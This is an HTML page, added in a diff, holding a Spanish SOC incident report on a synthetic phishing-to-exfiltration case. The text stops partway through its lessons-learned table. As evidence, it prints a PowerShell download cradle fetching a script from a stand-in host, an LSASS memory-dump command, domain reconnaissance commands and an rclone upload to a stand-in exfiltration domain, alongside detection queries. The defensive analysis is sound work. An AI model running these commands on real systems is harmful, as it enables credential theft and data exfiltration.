@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Incidente Talleres Orbe · Investigación SOC · Juan Luis Navarro Giménez</title>
+<meta name="description" content="Investigación de un incidente de exfiltración con datos sintéticos: línea de tiempo, reglas Sigma, IOC, MITRE ATT&amp;CK y lecciones aprendidas.">
+<link rel="icon" href="../../img/favicon.svg" type="image/svg+xml">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.setAttribute('data-theme',t)}catch(e){}</script>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=VT323&display=swap">
+<link rel="stylesheet" href="../../css/style.css">
+<style>
+.doc{max-width:none}
+.doc h1{font:400 clamp(34px,6vw,54px)/1.05 var(--disp);margin:6px 0 14px}
+.doc h2{font:700 19px var(--mono);margin:40px 0 12px;padding-top:14px;border-top:1px dashed var(--line)}
+.doc h2::before{content:"## ";color:var(--ps)}
+.doc h3{font:700 16px var(--mono);margin:30px 0 10px}
+.doc h3::before{content:"### ";color:var(--dim);font-weight:400}
+.doc p,.doc li{max-width:80ch}
+.doc ol,.doc ul{padding-left:24px;margin:0 0 14px}
+.doc li{margin-bottom:4px}
+.doc blockquote{margin:16px 0;padding:10px 16px;border:1px solid var(--line);background:var(--desk);max-width:80ch}
+.doc blockquote p{margin:0}
+.doc code{font:400 .92em var(--mono);background:var(--desk);padding:0 4px;overflow-wrap:anywhere}
+.doc pre{background:var(--desk);border:1px solid var(--line);padding:12px 14px;margin:8px 0 16px}
+.doc pre code{background:none;padding:0;overflow-wrap:normal}
+.tw{overflow-x:auto;margin:8px 0 16px;max-width:100%}
+.doc table{border-collapse:collapse;font-size:13px;min-width:560px;width:100%}
+.doc th,.doc td{border:1px solid var(--line);padding:6px 9px;text-align:left;vertical-align:top}
+.doc th{background:var(--desk)}
+.doc td:first-child{white-space:nowrap}
+.doc table.tl td code{background:none;padding:0}
+.lv{font-weight:700}
+.lv-critical{color:#B3261E} .lv-high{color:#9A5B00} .lv-medium{color:#1F5FA8}
+:root[data-theme="dark"] .lv-critical{color:#FF8A80} :root[data-theme="dark"] .lv-high{color:#F2B35B} :root[data-theme="dark"] .lv-medium{color:#8AB4F8}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) .lv-critical{color:#FF8A80} :root:not([data-theme="light"]) .lv-high{color:#F2B35B} :root:not([data-theme="light"]) .lv-medium{color:#8AB4F8}}
+.toc{margin:6px 0 30px;padding-left:24px}
+.meta-row{display:flex;flex-wrap:wrap;gap:6px 18px;margin:0 0 22px;color:var(--dim)}
+.back{display:inline-block;margin-bottom:18px}
+</style>
+</head>
+<body>
+<div class="page" style="max-width:1080px">
+<div class="window">
+  <div class="bar"><span class="ttl">juanlu@portfolio: ~/proyectos/incidente-orbe</span><button type="button" id="theme-toggle" aria-label="Cambiar entre tema claro y oscuro">tema</button></div>
+  <main class="screen">
+    <a class="back" href="../../">cd ~</a>
+    <h2 class="cmd"><span class="ps" aria-hidden="true">juanlu@portfolio:~/proyectos/incidente-orbe$</span> cat informe.md</h2>
+    <div class="doc"><h1 id="investigacion-de-incidente-exfiltracion-en-talleres-orbe-s-l">Investigación de incidente: exfiltración en Talleres Orbe S.L.</h1></div>
+    <p class="meta-row"><span>autor: Juan Luis Navarro Giménez</span><span>fecha: diciembre 2026</span><span>tipo: respuesta a incidentes · SOC</span><span><a href="https://github.com/VII7-text/vii7-text.github.io/tree/main/proyectos/incidente-orbe" target="_blank" rel="noopener">código y datos en GitHub</a></span></p>
+    <nav aria-label="Índice"><p class="dim" style="margin:0">índice</p><ol class="toc"><li><a href="#resumen-ejecutivo">Resumen ejecutivo</a></li><li><a href="#alcance-y-fuentes-de-datos">Alcance y fuentes de datos</a></li><li><a href="#metodologia">Metodología</a></li><li><a href="#cadena-de-ataque">Cadena de ataque</a></li><li><a href="#linea-de-tiempo">Línea de tiempo</a></li><li><a href="#analisis-por-fases">Análisis por fases</a></li><li><a href="#alertas">Alertas</a></li><li><a href="#indicadores-de-compromiso">Indicadores de compromiso</a></li><li><a href="#consultas-para-el-siem">Consultas para el SIEM</a></li><li><a href="#respuesta-y-recuperacion-rs-rc">Respuesta y recuperación (RS, RC)</a></li><li><a href="#lecciones-aprendidas-id-im">Lecciones aprendidas (ID.IM)</a></li><li><a href="#limitaciones">Limitaciones</a></li><li><a href="#referencias">Referencias</a></li></ol></nav>
+    <article class="doc">
+
+<p>Un correo con una factura falsa dio a un atacante el control de un equipo de administración a las 09:14 (UTC). En 90 minutos robó las credenciales de una cuenta de soporte, saltó al servidor de ficheros y sacó 2,41 GB de planos de ingeniería. El SOC lo detectó a las 10:44, cuando la subida ya estaba en marcha, y lo contuvo a las 11:20.</p>
+<blockquote>
+<p><strong>Aviso de transparencia:</strong> caso de práctica con datos sintéticos. La empresa, las personas, los equipos y los dominios (<code>.example</code>) son ficticios y las IP pertenecen a rangos de documentación (RFC 5737). Los registros se generan con un script incluido en el repositorio, así que cualquiera puede reproducir el análisis y obtener los mismos resultados.</p>
+</blockquote>
+<h2 id="resumen-ejecutivo">Resumen ejecutivo</h2>
+<div class="tw"><table>
+<thead>
+<tr>
+<th>Dato</th>
+<th>Valor</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Clasificación</td>
+<td>Exfiltración de datos tras compromiso por phishing · prioridad P1</td>
+</tr>
+<tr>
+<td>Equipos afectados</td>
+<td>PC-ADM-07 (puesto de administración) y SRV-FILES01 (servidor de ficheros)</td>
+</tr>
+<tr>
+<td>Cuentas afectadas</td>
+<td><code>lortega</code> (usuaria del puesto) y <code>adm.soporte</code> (cuenta privilegiada de soporte)</td>
+</tr>
+<tr>
+<td>Datos afectados</td>
+<td>Carpeta <code>D:\Compartido\Ingenieria</code>: 2,41 GB comprimidos y cifrados por el atacante</td>
+</tr>
+<tr>
+<td>Primera actividad maliciosa</td>
+<td>17/11/2026 09:14:06 UTC</td>
+</tr>
+<tr>
+<td>Detección</td>
+<td>10:44:14 UTC, por la regla de subida masiva desde un servidor</td>
+</tr>
+<tr>
+<td>Contención</td>
+<td>11:20 UTC (aislamiento de los dos equipos y bloqueo de la cuenta)</td>
+</tr>
+<tr>
+<td>Tiempo hasta la detección</td>
+<td>1 h 30 min</td>
+</tr>
+<tr>
+<td>Tiempo total de exposición</td>
+<td>2 h 06 min</td>
+</tr>
+</tbody>
+</table></div>
+<p>Solo existía una regla capaz de ver el ataque, y saltó cuando la exfiltración llevaba seis minutos. Las diez reglas Sigma escritas durante la investigación detectan la primera fase a las 09:14:06, 90 minutos antes y antes de que salga ningún dato.</p>
+<p>Las tres acciones con más impacto:</p>
+<ol>
+<li>Bloquear las macros en documentos que llegan de internet y activar las reglas ASR de Microsoft Defender que impiden que Office lance procesos hijos.</li>
+<li>Prohibir que las cuentas privilegiadas inicien sesión en puestos de usuario (modelo de niveles) y activar la protección de LSA.</li>
+<li>Impedir que los servidores salgan a internet salvo a destinos aprobados, y desplegar las reglas de detección de este informe.</li>
+</ol>
+<h2 id="alcance-y-fuentes-de-datos">Alcance y fuentes de datos</h2>
+<p>La investigación cubre la ventana del 17/11/2026 de 07:30 a 11:30 UTC, más el inicio de sesión de la tarde anterior que explica el robo de credenciales. Todas las horas del informe están en UTC.</p>
+<div class="tw"><table>
+<thead>
+<tr>
+<th>Fuente</th>
+<th>Archivo</th>
+<th>Eventos</th>
+<th>Contenido</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Windows y Sysmon</td>
+<td><a href="datos/windows.ndjson">datos/windows.ndjson</a></td>
+<td>286</td>
+<td>Seguridad (4624, 4625, 4672), Sistema (7045) y Sysmon (1, 3, 10, 11, 13) de 6 puestos y 3 servidores</td>
+</tr>
+<tr>
+<td>Proxy web</td>
+<td><a href="datos/proxy.csv">datos/proxy.csv</a></td>
+<td>706</td>
+<td>Navegación con inspección TLS: URL, bytes, User-Agent y categoría</td>
+</tr>
+<tr>
+<td>Pasarela de correo</td>
+<td><a href="datos/correo.csv">datos/correo.csv</a></td>
+<td>37</td>
+<td>Remitente, adjunto, hash, SPF, DKIM y veredicto</td>
+</tr>
+</tbody>
+</table></div>
+<p>La mayor parte de los eventos es actividad normal (navegación, Office, Teams, inicios de sesión, tareas de servidores), mezclada con el ataque como ocurriría en un entorno real.</p>
+<h2 id="metodologia">Metodología</h2>
+<p>La respuesta sigue la guía NIST SP 800-61 Rev. 3 (2025), que organiza la gestión de incidentes con las funciones del NIST CSF 2.0: detectar (DE), responder (RS), recuperar (RC) y la mejora continua de identificar (ID.IM). El análisis de los registros es reproducible:</p>
+<ol>
+<li><strong>Detección.</strong> El script <a href="herramientas/analizar.py">herramientas/analizar.py</a> aplica las 10 reglas Sigma de <a href="reglas/sigma/">reglas/sigma/</a> con un evaluador propio, y dos correlaciones que Sigma básico no expresa: balizamiento periódico y subida masiva desde un servidor.</li>
+<li><strong>Pivotado.</strong> De las alertas se extraen indicadores (dominios, IP, ficheros, hashes, remitentes) y cuentas comprometidas. Después se buscan en todas las fuentes.</li>
+<li><strong>Línea de tiempo.</strong> Se ordena todo lo encontrado. Las 125 balizas y los 46 trozos de la exfiltración se resumen en una fila cada uno.</li>
+<li><strong>Mapeo.</strong> Cada paso se asocia a su técnica de MITRE ATT&amp;CK.</li>
+</ol>
+<pre><code class="language-bash">pip install pyyaml
+python3 herramientas/generar_datos.py   # opcional: vuelve a crear los registros
+python3 herramientas/analizar.py        # escribe resultados/alertas.csv, iocs.csv y linea_de_tiempo.csv
+</code></pre>
+<h2 id="cadena-de-ataque">Cadena de ataque</h2>
+<pre><code class="language-text">  08:52  correo «Factura pendiente 2026-1187» desde proveedor-metal.example (parecido a proveedormetal.example)
+    │
+  09:14  la usuaria abre el .docm → Word lanza PowerShell oculto → descarga updsvc.exe     T1566.001 T1204.002 T1059.001
+    │
+  09:15  persistencia en clave Run · balizas HTTPS a cdn-update.example cada ~60 s          T1547.001 T1071.001
+    │
+  09:31  reconocimiento: Domain Admins, controladores de dominio, recursos de SRV-FILES01   T1087.002 T1018 T1135
+    │
+  09:46  volcado de LSASS con comsvcs.dll → credenciales de adm.soporte en memoria          T1003.001
+    │      (adm.soporte había iniciado sesión por RDP en este puesto el día anterior)
+  10:04  adm.soporte entra en SRV-FILES01 con PsExec                                       T1021.002 T1569.002
+    │
+  10:12  7-Zip con contraseña sobre D:\Compartido\Ingenieria                                T1560.001
+    │
+  10:38  rclone sube 2,41 GB a files-share.example en 14 minutos                            T1567.002
+    │
+  10:44  ▲ salta la regla de subida masiva → triaje del SOC → contención a las 11:20
+</code></pre>
+<h2 id="linea-de-tiempo">Línea de tiempo</h2>
+<p>Generada por el script en <a href="resultados/linea_de_tiempo.csv">resultados/linea_de_tiempo.csv</a>. Los comandos largos están recortados; el CSV los tiene completos.</p>
+<div class="tw"><table class="tl"><thead><tr><th>Hora</th><th>Fuente</th><th>Equipo</th><th>Evento</th></tr></thead><tbody><tr><td>16/11 16:40:00</td><td>windows</td><td>PC-ADM-07</td><td><code>Inicio de sesión de adm.soporte (tipo 10) desde 10.20.10.90 (PC-SOPORTE-01)</code></td></tr><tr><td>08:52:31</td><td>correo</td><td>pasarela-correo</td><td><code>Correo de facturas@proveedor-metal.example a lortega@talleresorbe.example: «Factura pendiente 2026-1187» con Factura_2026-1187.docm (delivered)</code></td></tr><tr><td>09:13:58</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso WINWORD.EXE (padre OUTLOOK.EXE): &quot;WINWORD.EXE&quot; /n &quot;C:\Users\lortega\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\7QK2M1ZD\Factura_2026-1187.docm&quot; /o…</code></td></tr><tr><td>09:14:06</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso powershell.exe (padre WINWORD.EXE): powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8Adw…</code></td></tr><tr><td>09:14:07</td><td>proxy</td><td>PC-ADM-07</td><td><code>GET http://cdn-update.example/s.ps1 → 200 (0.00 MB) UA=Mozilla/5.0 (Windows NT; Win</code></td></tr><tr><td>09:14:40</td><td>proxy</td><td>PC-ADM-07</td><td><code>GET http://cdn-update.example/updsvc.exe → 200 (0.32 MB) UA=Mozilla/5.0 (Windows NT; Win</code></td></tr><tr><td>09:14:41</td><td>windows</td><td>PC-ADM-07</td><td><code>Fichero creado: C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe</code></td></tr><tr><td>09:14:44</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso updsvc.exe (padre powershell.exe): &quot;C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe&quot;</code></td></tr><tr><td>09:15:02</td><td>windows</td><td>PC-ADM-07</td><td><code>Registro: HKU\S-1-5-21-3311-1007\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveSync = C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe</code></td></tr><tr><td>09:15:10</td><td>proxy</td><td>PC-ADM-07</td><td><code>Balizamiento HTTPS: 125 POST a https://cdn-update.example/api/v2/sync hasta las 11:19:06 (≈ uno por minuto)</code></td></tr><tr><td>09:16:07</td><td>windows</td><td>PC-ADM-07</td><td><code>Sysmon registra 38 conexiones de updsvc.exe a cdn-update.example (203.0.113.45:443) hasta las 11:18:07</code></td></tr><tr><td>09:31:12</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso cmd.exe (padre updsvc.exe): cmd.exe /c whoami /all</code></td></tr><tr><td>09:31:21</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net group &quot;Domain Admins&quot; /domain</code></td></tr><tr><td>09:31:30</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso cmd.exe (padre updsvc.exe): cmd.exe /c nltest /dclist:orbe.local</code></td></tr><tr><td>09:31:39</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net view \\SRV-FILES01</code></td></tr><tr><td>09:31:48</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net session</code></td></tr><tr><td>09:46:51</td><td>windows</td><td>PC-ADM-07</td><td><code>Proceso rundll32.exe (padre cmd.exe): rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\Users\Public\d.dmp full</code></td></tr><tr><td>09:46:52</td><td>windows</td><td>PC-ADM-07</td><td><code>rundll32.exe abre C:\Windows\System32\lsass.exe con acceso 0x1FFFFF</code></td></tr><tr><td>09:46:55</td><td>windows</td><td>PC-ADM-07</td><td><code>Fichero creado: C:\Users\Public\d.dmp</code></td></tr><tr><td>09:49:20</td><td>proxy</td><td>PC-ADM-07</td><td><code>POST https://cdn-update.example/api/v2/upload → 200 (48.23 MB) UA=Mozilla/5.0 (Windows NT 10.0</code></td></tr><tr><td>10:04:37</td><td>windows</td><td>SRV-FILES01</td><td><code>Inicio de sesión de adm.soporte (tipo 3) desde 10.20.10.37 (PC-ADM-07)</code></td></tr><tr><td>10:04:37</td><td>windows</td><td>SRV-FILES01</td><td><code>Privilegios especiales para adm.soporte: SeDebugPrivilege SeBackupPrivilege SeTakeOwnershipPrivilege</code></td></tr><tr><td>10:04:39</td><td>windows</td><td>SRV-FILES01</td><td><code>Servicio instalado: PSEXESVC (%SystemRoot%\PSEXESVC.exe)</code></td></tr><tr><td>10:06:02</td><td>windows</td><td>SRV-FILES01</td><td><code>Fichero creado: C:\ProgramData\7za.exe</code></td></tr><tr><td>10:06:05</td><td>windows</td><td>SRV-FILES01</td><td><code>Fichero creado: C:\ProgramData\rclone.exe</code></td></tr><tr><td>10:06:08</td><td>windows</td><td>SRV-FILES01</td><td><code>Fichero creado: C:\ProgramData\rc.conf</code></td></tr><tr><td>10:12:18</td><td>windows</td><td>SRV-FILES01</td><td><code>Proceso 7za.exe (padre PSEXESVC.exe): C:\ProgramData\7za.exe a -mx1 -pOrb3!26 C:\ProgramData\bk.7z D:\Compartido\Ingenieria\*</code></td></tr><tr><td>10:36:50</td><td>windows</td><td>SRV-FILES01</td><td><code>Fichero creado: C:\ProgramData\bk.7z</code></td></tr><tr><td>10:38:02</td><td>windows</td><td>SRV-FILES01</td><td><code>Proceso rclone.exe (padre PSEXESVC.exe): C:\ProgramData\rclone.exe copy C:\ProgramData\bk.7z remote:bk --config C:\ProgramData\rc.conf --transfers 4 -q</code></td></tr><tr><td>10:38:05</td><td>proxy</td><td>SRV-FILES01</td><td><code>Exfiltración: 46 PUT de 52 MB a https://files-share.example/upload/ hasta las 10:52:16, 2.41 GB en total, UA=rclone/v1.68.1</code></td></tr></tbody></table></div>
+
+<h2 id="analisis-por-fases">Análisis por fases</h2>
+<h3 id="1-acceso-inicial-correo-de-phishing">1. Acceso inicial: correo de phishing</h3>
+<p>A las 08:52:31 la pasarela entregó un correo de <code>facturas@proveedor-metal.example</code> a <code>lortega</code> con el adjunto <code>Factura_2026-1187.docm</code>. El dominio imita a <code>proveedormetal.example</code>, un proveedor real de la empresa, con un guion añadido. SPF pasó porque el atacante controla su propio dominio; no había DKIM y la puntuación de spam fue baja (3,1). Un adjunto <code>.docm</code> (Word con macros) de un dominio registrado hace poco era motivo suficiente para cuarentena.</p>
+<h3 id="2-ejecucion-y-primera-descarga">2. Ejecución y primera descarga</h3>
+<p>A las 09:13:58 Outlook abrió el documento en Word y, ocho segundos después, Word lanzó PowerShell con la ventana oculta y un comando en Base64. El script lo decodifica:</p>
+<pre><code class="language-powershell">IEX (New-Object Net.WebClient).DownloadString('http://cdn-update.example/s.ps1')
+</code></pre>
+<p>El proxy confirma la descarga de <code>s.ps1</code> (09:14:07) y de <code>updsvc.exe</code> (09:14:40), las dos con el User-Agent de PowerShell. El binario se guardó en <code>C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe</code> y se ejecutó a las 09:14:44.</p>
+<h3 id="3-persistencia-y-mando-y-control">3. Persistencia y mando y control</h3>
+<p>A las 09:15:02 <code>updsvc.exe</code> creó el valor <code>OneDriveSync</code> en la clave <code>HKCU\...\CurrentVersion\Run</code>, con un nombre que imita al de OneDrive para pasar desapercibido. Desde las 09:15:10 envió 125 peticiones POST a <code>https://cdn-update.example/api/v2/sync</code>, una por minuto con una variación de pocos segundos. Ese ritmo constante es lo que delata un implante: ningún usuario navega así.</p>
+<h3 id="4-reconocimiento">4. Reconocimiento</h3>
+<p>Entre las 09:31:12 y las 09:31:48, el implante lanzó cinco comandos a través de <code>cmd.exe</code>: <code>whoami /all</code>, <code>net group "Domain Admins" /domain</code>, <code>nltest /dclist:orbe.local</code>, <code>net view \\SRV-FILES01</code> y <code>net session</code>. El atacante buscaba cuentas privilegiadas y el servidor donde están los datos.</p>
+<h3 id="5-robo-de-credenciales">5. Robo de credenciales</h3>
+<p>A las 09:46:51 se ejecutó <code>rundll32.exe comsvcs.dll, MiniDump</code> contra el proceso 664 (LSASS). Sysmon registró el acceso completo a la memoria de LSASS (<code>0x1FFFFF</code>) y la creación de <code>C:\Users\Public\d.dmp</code>. A las 09:49:20 el implante envió 48 MB a su servidor: el tamaño encaja con el volcado.</p>
+<p>El volcado contenía credenciales de <code>adm.soporte</code> porque el día anterior, a las 16:40, esa cuenta inició sesión por escritorio remoto (tipo 10) en PC-ADM-07 desde PC-SOPORTE-01. Windows guarda en memoria las credenciales de las sesiones interactivas. Esta es la causa raíz del salto al servidor. Además, <code>lortega</code> era administradora local de su equipo, condición necesaria para volcar LSASS.</p>
+<h3 id="6-movimiento-lateral">6. Movimiento lateral</h3>
+<p>A las 10:04:37 <code>adm.soporte</code> inició sesión en red (tipo 3) en SRV-FILES01 desde 10.20.10.37 (PC-ADM-07), recibió privilegios especiales y, dos segundos después, se instaló el servicio <code>PSEXESVC</code>. Es la huella de PsExec. Una cuenta de soporte conectándose a un servidor desde el puesto de una usuaria de administración no encaja con su uso normal.</p>
+<h3 id="7-recoleccion-y-exfiltracion">7. Recolección y exfiltración</h3>
+<p>A las 10:06 aparecieron en <code>C:\ProgramData</code> tres ficheros copiados por SMB: <code>7za.exe</code>, <code>rclone.exe</code> y su configuración <code>rc.conf</code>. A las 10:12:18 7-Zip comprimió <code>D:\Compartido\Ingenieria</code> en <code>bk.7z</code> con contraseña; el archivo quedó listo a las 10:36:50. A las 10:38:02 rclone empezó a subirlo a <code>files-share.example</code> en 46 trozos de 52 MB. Terminó a las 10:52:16: 2,41 GB en 14 minutos, desde un servidor que no tiene motivo para usar almacenamiento en la nube.</p>
+<h3 id="8-deteccion-y-respuesta">8. Detección y respuesta</h3>
+<div class="tw"><table>
+<thead>
+<tr>
+<th>Hora</th>
+<th>Acción</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>10:44:14</td>
+<td>La regla de volumen supera 1 GB en 30 minutos desde SRV-FILES01 y genera una alerta crítica</td>
+</tr>
+<tr>
+<td>10:51</td>
+<td>Triaje de nivel 1: destino sin categorizar, agente rclone, servidor sin uso de nube autorizado</td>
+</tr>
+<tr>
+<td>10:58</td>
+<td>Escalado a nivel 2 y apertura del incidente P1</td>
+</tr>
+<tr>
+<td>11:05</td>
+<td>Pivotado por la cuenta <code>adm.soporte</code> hasta PC-ADM-07 y el implante</td>
+</tr>
+<tr>
+<td>11:20</td>
+<td>Aislamiento de PC-ADM-07 y SRV-FILES01 desde el EDR, bloqueo de <code>adm.soporte</code> y de los dominios e IP en el proxy</td>
+</tr>
+</tbody>
+</table></div>
+<p>La última baliza registrada es de las 11:19:06, justo antes del aislamiento. Las horas de triaje y escalado son las del registro de la plataforma de tickets; no salen de los registros analizados.</p>
+<h2 id="alertas">Alertas</h2>
+<p>Resultado de ejecutar <code>analizar.py</code> (<a href="resultados/alertas.csv">resultados/alertas.csv</a>). Antes del incidente solo existía la regla de subida masiva; las demás se escribieron durante la investigación.</p>
+<div class="tw"><table class=""><thead><tr><th>Hora</th><th>Nivel</th><th>Regla</th><th>Equipo</th><th>ATT&amp;CK</th></tr></thead><tbody><tr><td>09:14:06</td><td><span class="lv lv-high">alta</span></td><td>Office lanza una consola o intérprete de scripts</td><td>PC-ADM-07</td><td>T1204.002 T1059.001</td></tr><tr><td>09:14:06</td><td><span class="lv lv-high">alta</span></td><td>PowerShell con comando codificado y ventana oculta</td><td>PC-ADM-07</td><td>T1059.001 T1027</td></tr><tr><td>09:14:07</td><td><span class="lv lv-medium">media</span></td><td>Descarga con el agente de usuario de PowerShell</td><td>PC-ADM-07</td><td>T1105</td></tr><tr><td>09:14:40</td><td><span class="lv lv-medium">media</span></td><td>Descarga con el agente de usuario de PowerShell</td><td>PC-ADM-07</td><td>T1105</td></tr><tr><td>09:15:02</td><td><span class="lv lv-medium">media</span></td><td>Persistencia en clave Run apuntando a AppData</td><td>PC-ADM-07</td><td>T1547.001</td></tr><tr><td>09:15:10</td><td><span class="lv lv-high">alta</span></td><td>Balizamiento periódico (correlación)</td><td>PC-ADM-07</td><td>T1071.001</td></tr><tr><td>09:31:21</td><td><span class="lv lv-medium">media</span></td><td>Enumeración de administradores y controladores de dominio</td><td>PC-ADM-07</td><td>T1087.002 T1018</td></tr><tr><td>09:31:30</td><td><span class="lv lv-medium">media</span></td><td>Enumeración de administradores y controladores de dominio</td><td>PC-ADM-07</td><td>T1087.002 T1018</td></tr><tr><td>09:46:51</td><td><span class="lv lv-critical">crítica</span></td><td>Volcado de LSASS con comsvcs.dll</td><td>PC-ADM-07</td><td>T1003.001</td></tr><tr><td>09:46:52</td><td><span class="lv lv-high">alta</span></td><td>Acceso completo a la memoria de LSASS</td><td>PC-ADM-07</td><td>T1003.001</td></tr><tr><td>10:04:39</td><td><span class="lv lv-medium">media</span></td><td>Instalación del servicio de PsExec</td><td>SRV-FILES01</td><td>T1021.002 T1569.002</td></tr><tr><td>10:12:18</td><td><span class="lv lv-high">alta</span></td><td>Compresión con contraseña desde ProgramData</td><td>SRV-FILES01</td><td>T1560.001</td></tr><tr><td>10:38:02</td><td><span class="lv lv-high">alta</span></td><td>Ejecución de rclone</td><td>SRV-FILES01</td><td>T1567.002</td></tr><tr><td>10:44:14</td><td><span class="lv lv-critical">crítica</span></td><td>Subida masiva desde un servidor (correlación)</td><td>SRV-FILES01</td><td>T1567.002 T1048</td></tr></tbody></table></div>
+
+<p>Ninguna regla salta con la actividad normal de los registros. En un entorno real habría que ajustar las exclusiones descritas en el campo <code>falsepositives</code> de cada regla.</p>
+<h2 id="indicadores-de-compromiso">Indicadores de compromiso</h2>
+<p>Extraídos de forma automática (<a href="resultados/iocs.csv">resultados/iocs.csv</a>). Los hashes son ficticios.</p>
+<div class="tw"><table class=""><thead><tr><th>Tipo</th><th>Valor</th><th>Contexto</th></tr></thead><tbody><tr><td>remitente</td><td><code>facturas@proveedor-metal.example</code></td><td>Correo de phishing: Factura pendiente 2026-1187</td></tr><tr><td>adjunto</td><td><code>Factura_2026-1187.docm</code></td><td>Documento con macros recibido por correo</td></tr><tr><td>sha256</td><td><code>9f2c4e7a1b3d5f6081a2c3e4f5a6b7c8d9e0f1a2b3c4d5e6f708192a3b4c5d6e</code></td><td>Hash del adjunto Factura_2026-1187.docm</td></tr><tr><td>url</td><td><code>http://cdn-update.example/s.ps1</code></td><td>Descarga de la primera fase (PowerShell decodificado)</td></tr><tr><td>dominio</td><td><code>cdn-update.example</code></td><td>Mando y control / descarga</td></tr><tr><td>ip</td><td><code>203.0.113.45</code></td><td>Resuelve cdn-update.example</td></tr><tr><td>fichero</td><td><code>C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe</code></td><td>Creado en PC-ADM-07 por C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</td></tr><tr><td>sha256</td><td><code>4b1d6e0c9a7f3e2d1c0b9a8f7e6d5c4b3a2918f7e6d5c4b3a291807f6e5d4c3b</code></td><td>Binario updsvc.exe</td></tr><tr><td>fichero</td><td><code>C:\Users\Public\d.dmp</code></td><td>Creado en PC-ADM-07 por C:\Windows\System32\rundll32.exe</td></tr><tr><td>fichero</td><td><code>C:\ProgramData\7za.exe</code></td><td>Creado en SRV-FILES01 por System</td></tr><tr><td>fichero</td><td><code>C:\ProgramData\rclone.exe</code></td><td>Creado en SRV-FILES01 por System</td></tr><tr><td>fichero</td><td><code>C:\ProgramData\rc.conf</code></td><td>Creado en SRV-FILES01 por System</td></tr><tr><td>fichero</td><td><code>C:\ProgramData\bk.7z</code></td><td>Creado en SRV-FILES01 por C:\ProgramData\7za.exe</td></tr><tr><td>dominio</td><td><code>files-share.example</code></td><td>Destino de la exfiltración</td></tr><tr><td>ip</td><td><code>198.51.100.23</code></td><td>Resuelve files-share.example</td></tr></tbody></table></div>
+
+<h2 id="consultas-para-el-siem">Consultas para el SIEM</h2>
+<p>Las mismas detecciones, escritas para Splunk (SPL), para buscar los indicadores en el resto de la red:</p>
+<pre><code class="language-spl"># Office lanzando consolas
+index=sysmon EventCode=1 (ParentImage=&quot;*\\WINWORD.EXE&quot; OR ParentImage=&quot;*\\EXCEL.EXE&quot;)
+  (Image=&quot;*\\powershell.exe&quot; OR Image=&quot;*\\cmd.exe&quot;)
+| table _time host User ParentImage Image CommandLine
+
+# Otros equipos que hayan contactado con la infraestructura del atacante
+index=proxy (url=&quot;*cdn-update.example*&quot; OR url=&quot;*files-share.example*&quot; OR dest_ip IN (&quot;203.0.113.45&quot;,&quot;198.51.100.23&quot;))
+| stats count min(_time) as primera max(_time) as ultima by src_host
+
+# Balizamiento: destinos con peticiones muy regulares
+index=proxy method=POST | sort 0 _time | streamstats current=f last(_time) as prev by src_host url
+| eval delta=_time-prev | stats count avg(delta) as media stdev(delta) as desv by src_host url
+| where count&gt;30 AND desv/media&lt;0.25
+</code></pre>
+<p>La búsqueda en el resto de equipos no encontró más conexiones a los dominios ni a las IP del atacante.</p>
+<h2 id="respuesta-y-recuperacion-rs-rc">Respuesta y recuperación (RS, RC)</h2>
+<p><strong>Contención (hecho):</strong> aislamiento de los dos equipos, bloqueo de <code>adm.soporte</code>, bloqueo de dominios e IP en proxy y cortafuegos, cuarentena del correo en todos los buzones.</p>
+<p><strong>Erradicación:</strong></p>
+<ul>
+<li>Reinstalar PC-ADM-07 desde una imagen limpia; no basta con borrar el implante.</li>
+<li>Eliminar de SRV-FILES01 los ficheros de <code>C:\ProgramData</code> (7za, rclone, rc.conf, bk.7z) tras conservarlos como evidencia.</li>
+<li>Restablecer las contraseñas de <code>lortega</code>, <code>adm.soporte</code> y de toda cuenta con sesión en PC-ADM-07 en los últimos 30 días.</li>
+<li>Restablecer dos veces la contraseña de la cuenta <code>krbtgt</code> si se confirma que alguna cuenta comprometida tenía permisos de administración del dominio.</li>
+</ul>
+<p><strong>Recuperación:</strong> devolver los equipos a producción con vigilancia reforzada durante 30 días, usando las reglas de este informe.</p>
+<p><strong>Impacto y notificación:</strong> la carpeta exfiltrada contiene planos y especificaciones técnicas. Según el inventario de datos no incluye datos personales, por lo que no aplica la notificación a la AEPD; se documenta esta valoración para el delegado de protección de datos. Se informa a la dirección del riesgo para la propiedad intelectual y se valora la denuncia.</p>
+<h2 id="lecciones-aprendidas-id-im">Lecciones aprendidas (ID.IM)</h2>
+<div class="tw"><table>
+<thead>
+<tr>
+<th>Problema detectado</th>
+<th>Medida</th>
+<th>Plazo</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Las macros de un documento de internet se ejecutaron</td>
+<td>Bloquear macros con marca de internet (GPO) y regla ASR «Bloquear procesos hijos de Office»</td>
+<td>7 días</td>
